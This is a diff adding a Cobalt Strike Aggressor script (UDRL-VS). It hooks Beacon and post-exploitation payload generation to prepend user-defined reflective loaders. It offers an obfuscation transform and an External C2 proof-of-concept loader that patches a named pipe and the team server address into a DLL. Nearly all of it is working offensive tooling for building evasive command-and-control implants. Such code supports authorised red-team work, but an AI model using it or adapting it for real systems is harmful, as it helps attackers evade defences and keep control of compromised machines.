@@ -1,0 +1,239 @@
+# ------------------------------------
+# Include Sleep library
+# ------------------------------------
+include(getFileProper(script_resource("sleep"), "config.cna"));
+include(getFileProper(script_resource("sleep"), "dialog.cna"));
+include(getFileProper(script_resource("sleep"), "extc2.cna"));
+include(getFileProper(script_resource("sleep"), "obfuscate.cna"));
+include(getFileProper(script_resource("sleep"), "lznt1.cna"));
+include(getFileProper(script_resource("sleep"), "utils.cna"));
+
+# ------------------------------------
+# Define global variables
+# ------------------------------------
+global('$export_debug_beacon $external_c2_ip_address $external_c2_port $external_c2_pipe_name $pipe_name $selected_beacon_loader $selected_postex_loader %BEACON_LOADER_NAMES %CONFIGURATION_OBJECTS %DEFAULT_CONFIG %POSTEX_LOADER_NAMES');
+
+%BEACON_LOADER_NAMES = ohash(
+    none => "Default (Built-in)",
+    default-loader => "Default (UDRL-VS)",
+    obfuscation-loader => "Obfuscation",
+    bud-loader => "Beacon User Data",
+    extc2-loader => "External C2",
+);
+
+%POSTEX_LOADER_NAMES = ohash(
+    none => "Default (Built-in)",
+    postex-loader => "Default (UDRL-VS)",
+);
+
+# The extc2-loader is a PoC. Therefore, it requires network visibility of the team server and uses the default External C2 port 2222.
+$external_c2_ip_address = localip();
+
+# This port number is also hardcoded in Utils.cpp in the extc2-dll project. 
+$external_c2_port = 2222;
+
+%DEFAULT_CONFIG = %(
+    beacon_loader => "Default (UDRL-VS)",
+    postex_loader => "Default (UDRL-VS)",
+    external_c2_ip_address => $external_c2_ip_address,
+    external_c2_pipe_name => "EXTC2PIPE",
+);
+
+# Global variable used for exporting Debug Beacons 
+$export_debug_beacon = 0;
+
+# ------------------------------------
+# Set the Beacon loader helper function.
+#
+# $1 = Beacon payload file name
+# $2 = Beacon payload (dll binary)
+# $3 = Beacon architecture (x86/x64)
+# $4 = User defined options map provided via the restapi
+#
+# returns The Beacon executable payload updated with the user defined reflective loader.
+# ------------------------------------
+sub beacon_rdll_generate_helper {
+    # Declare local variables
+    local('$arch $beacon $extc2_dll $extc2_dll_path $file_handle $ldr $loader_name $loader_path $payload $raw_size_of_beacon %config %options');
+
+    $beacon = $2;
+    $arch = $3;
+    %options = $4;
+
+    # Get the current config 
+    %config = get_config();
+
+    # The Rest API provides a user defined options map, use information from it
+    # to override the beacon_loader as the Udrl selector is not available
+    if ("beacon_loader" in %options) {
+        $loader_name = get_selected_beacon_loader(%options);
+    } else {
+        $loader_name = get_selected_beacon_loader(%config);
+    }
+
+    print_info("Selected loader: " . $loader_name);
+
+    # Fall back to built-in Beacon loader
+    if ($loader_name eq "none" && $export_debug_beacon != 1) {
+        print_info("Using the Cobalt Strike built-in Beacon loader");
+        return %(status => 1, result => $null, information => "Using the Cobalt Strike built-in Beacon loader.");
+    }
+
+    if ($loader_name eq "obfuscation-loader") {
+        print_info("Applying transforms");
+        $beacon = obfuscate($beacon, $arch);
+    }
+
+    if ($loader_name eq "extc2-loader") {
+        # Get the External C2 DLL
+        $extc2_dll_path = getFileProper(script_resource("bin"), $loader_name, , "extc2-dll", "Release", $arch, "extc2-dll.dll");
+        $file_handle = openf($extc2_dll_path);
+        $extc2_dll = readb($file_handle, -1);
+        closef($file_handle);
+        if (strlen($extc2_dll) == 0) {
+            print_error("Error: Failed to read $extc2_dll_path $+ .");
+            return %(status => 0, result => $null, error => "Error: Failed to read $extc2_dll_path $+ .");
+        }
+
+        # Stomp the pipe name and the External C2 server's IP address in to the External C2 DLL
+        $extc2_dll = strrep_pad($extc2_dll, "EXTC2_PIPE_NAME_PLEASE_DO_NOT_CHANGE_OR_REMOVE", %config['external_c2_pipe_name']);
+        $extc2_dll = strrep_pad($extc2_dll, "999.999.999.999", %config['external_c2_ip_address']);
+    
+        # Pack the raw size of Beacon to simplify the loader
+        $raw_size_of_beacon = pack("I-", strlen($beacon));
+    
+        # Create the Beacon payload
+        $beacon = $raw_size_of_beacon . $beacon . $extc2_dll;
+    }
+
+    # Output the Beacon payload for Debugging (without the loader)
+    if ($export_debug_beacon == 1) {
+        print_info("Exporting debug Beacon");
+
+        # Reset the debug value
+        $export_debug_beacon = 0;
+
+        return %(status => 1, result => $beacon, information => "Exporting debug Beacon.");
+    }
+
+    # Get the required loader
+    $loader_path = getFileProper(script_resource("bin"), $loader_name, "Release", $arch , $loader_name . "." . $arch . ".bin" );
+    print_info("Beacon loader path: $loader_path");
+    $file_handle = openf($loader_path);
+    $ldr = readb($file_handle, -1);
+    closef($file_handle);
+
+    if (strlen($ldr) == 0) {
+        print_error("Error: Failed to read $loader_path $+ .");
+        return %(status => 0, result => $null, error => "Error: Failed to read $loader_path $+ .");
+    }
+
+    # Prepend the UDRL in front of the Beacon payload
+    $payload = $ldr . $beacon;
+
+    print_info("Beacon payload generated. Total size: " . strlen($payload));
+    return %(status => 1, result => $payload, information => "Beacon payload generated. Total size: " . strlen($payload));
+}
+
+# ------------------------------------
+# Set the BEACON_RDLL_GENERATE Hook
+#
+# $1 = Beacon payload file name
+# $2 = Beacon payload (dll binary)
+# $3 = Beacon architecture (x86/x64)
+# $4 = User defined options map provided via the restapi
+#
+# returns The Beacon executable payload updated with the user defined reflective loader.
+# ------------------------------------
+set BEACON_RDLL_GENERATE {
+   return beacon_rdll_generate_helper($1, $2, $3, $4);
+}
+
+# ------------------------------------
+# Set the BEACON_RDLL_GENERATE_LOCAL Hook
+#
+# $1 = Beacon payload file name
+# $2 = Beacon payload (dll binary)
+# $3 = Beacon architecture (x86/x64)
+# $4 = Parent beacon ID
+# $5 = GetModuleHandleA pointer
+# $6 = GetProcAddress pointer
+# $7 = User defined options map provided via the restapi
+#
+# returns The Beacon executable payload updated with the user defined reflective loader.
+# ------------------------------------
+set BEACON_RDLL_GENERATE_LOCAL {
+   # Not using the Parent beacon ID, GetModuleHandleA, or GetProcAddress
+   return beacon_rdll_generate_helper($1, $2, $3, $7);
+}
+
+# ------------------------------------
+# Set the Postex loader hook
+#
+# $1 = Post-ex payload file name
+# $2 = Post-ex payload (dll binary)
+# $3 = Post-ex architecture (x86/x64)
+# $4 = Parent beacon ID
+# $5 = GetModuleHandleA pointer
+# $6 = GetProcAddress pointer
+#
+# returns The Post-ex payload updated with the user defined reflective loader.
+# ------------------------------------
+set POSTEX_RDLL_GENERATE {
+    local('$arch $bid $dll $file_handle $getmodule $getprocad $ldr $loader_name $loader_path $payload');
+    $dll = $2;
+    $arch = $3;
+    $bid = $4;
+    $getmodule = $5;
+    $getprocad = $6;
+
+    $loader_name = get_selected_postex_loader(get_config());
+
+    # Fall back to built-in Postex loader
+    if ($loader_name eq "none") {
+        print_info("Using the Cobalt Strike built-in Postex loader");
+        return $null;
+    }
+
+    # Get the required loader
+    $loader_path = getFileProper(script_resource("bin"), $loader_name, "Release", $arch , $loader_name . "." . $arch . ".bin" );
+    print_info("Postex loader path: " . $loader_path);
+    $file_handle = openf($loader_path);
+    $ldr = readb($file_handle, -1);
+    closef($file_handle);
+
+    if (strlen($ldr) == 0) {
+        show_error("Failed to read " . $loader_path . ". Falling back to the built-in Postex loader");
+        return $null;
+    }
+
+    # Prepend the UDRL in front of the Postex DLL
+    $payload = $ldr . $dll;   
+
+    print_info("Postex payload generated. Total size: " . strlen($payload));
+    return $payload;
+}
+
+# ------------------------------------
+# Remove the space for the reflective loader from Beacon template
+# ------------------------------------
+set BEACON_RDLL_SIZE {
+   return "0";
+}
+
+if (getAggressorClientType() eq "ui") {
+   # ------------------------------------
+   # Initialize menu item
+   # ------------------------------------
+   popup udrl_vs {
+      item "Preferences" {
+         show_config_dialog();
+      }
+   }
+   menubar("UDRL-VS", "udrl_vs");
+}
+
+# Set up the External C2/Pivot listeners
+setup_listeners();
+
+print_info("UDRL-VS Loaded");
